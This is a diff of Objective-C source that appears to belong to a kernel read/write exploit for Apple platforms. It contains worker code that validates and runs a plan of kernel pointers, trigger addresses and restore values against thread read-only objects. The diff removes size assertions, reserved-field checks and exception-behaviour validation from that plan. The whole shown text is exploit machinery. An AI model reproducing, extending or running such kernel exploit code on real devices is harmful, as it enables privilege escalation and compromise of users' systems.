@@ -14,8 +14,6 @@
 
 static NSString* const RCDuoWorkerIOErrorDomain = @"com.0xjohnny.krw.duo-worker-io";
 
-_Static_assert(sizeof(RCDuoTROPostWakePlan) == 64, "unexpected TRO post-wake plan size");
-_Static_assert(sizeof(RCDuoTROPlan) == 128, "unexpected TRO plan size");
 _Static_assert(sizeof(RCDuoTROResult) == 48, "unexpected TRO result size");
 
 typedef NS_ENUM(uint32_t, RCIOPhase) {
@@ -122,7 +120,7 @@ BOOL RCDuoWorkerIOTROBegin(RCDuoWorkerIO* io, const RCDuoTROPlan* plan, NSError*
         memset(state, 0, sizeof(*state));
         state->status = KRWStatusInvalidArgument;
     }
-    if (!state || io->pendingScript || io->postWakeScript || !plan || plan->reserved || state->threadCreated) {
+    if (!state || io->pendingScript || io->postWakeScript || !plan || state->threadCreated) {
         if (error) *error = RCIOError(10, @"invalid TRO worker start");
         return NO;
     }
@@ -299,21 +297,19 @@ static void* RCIOWorkerTROScript(void* rawState) {
     BOOL hasPostWake = plan.postWake.triggerAddress != 0;
     BOOL postWakeValid = YES;
     if (hasPostWake) {
-        postWakeValid = (plan.postWake.triggerAddress & 7) == 0 && RCDemoKernelPointer(plan.postWake.triggerAddress) && plan.postWake.reserved[0] == 0 && plan.postWake.reserved[1] == 0 &&
-                        (plan.behavior == (EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES) || plan.behavior == (EXCEPTION_STATE | MACH_EXCEPTION_CODES));
+        postWakeValid = (plan.postWake.triggerAddress & 7) == 0 && RCDemoKernelPointer(plan.postWake.triggerAddress);
         for (unsigned i = 0; i < 2 && postWakeValid; ++i) {
             postWakeValid = plan.postWake.restoreAddress[i] != 0 && (plan.postWake.restoreAddress[i] & 7) == 0 && RCDemoKernelPointer(plan.postWake.restoreAddress[i]);
         }
     } else {
-        postWakeValid = plan.postWake.triggerValue == 0 && plan.postWake.reserved[0] == 0 && plan.postWake.reserved[1] == 0;
+        postWakeValid = plan.postWake.triggerValue == 0;
         for (unsigned i = 0; i < 2 && postWakeValid; ++i) {
             postWakeValid = plan.postWake.restoreAddress[i] == 0 && plan.postWake.restoreValue[i] == 0;
         }
     }
-    BOOL behaviorValid = (plan.behavior == (EXCEPTION_STATE | MACH_EXCEPTION_CODES) || plan.behavior == (EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES)) && plan.flavor == ARM_THREAD_STATE64;
-    BOOL valid = !plan.reserved && plan.ownerCtid > 0 && plan.ownerCtid < UINT32_C(0x40000000) && RCDemoKernelPointer(plan.helperThread) && RCDemoKernelPointer(plan.dummyThread) &&
+    BOOL valid = plan.ownerCtid > 0 && plan.ownerCtid < UINT32_C(0x40000000) && RCDemoKernelPointer(plan.helperThread) && RCDemoKernelPointer(plan.dummyThread) &&
                  RCDemoKernelPointer(plan.dummyTro) && RCDemoKernelPointer(plan.targetTro) && plan.dummyTro != plan.targetTro && plan.dummyMutex == plan.dummyThread + o->thread_mutex_lck_mtx_data &&
-                 (plan.dummyMutex & 7) == 0 && plan.masks != 0 && behaviorValid && postWakeValid;
+                 (plan.dummyMutex & 7) == 0 && plan.masks != 0 && postWakeValid;
     if (!valid) {
         fprintf(stderr, "RC DUO WORKER_IO script_plan=INVALID\n");
         RCIOPublish(state, RCIOPhaseOwnerReady, KRWStatusInvalidArgument, NULL);
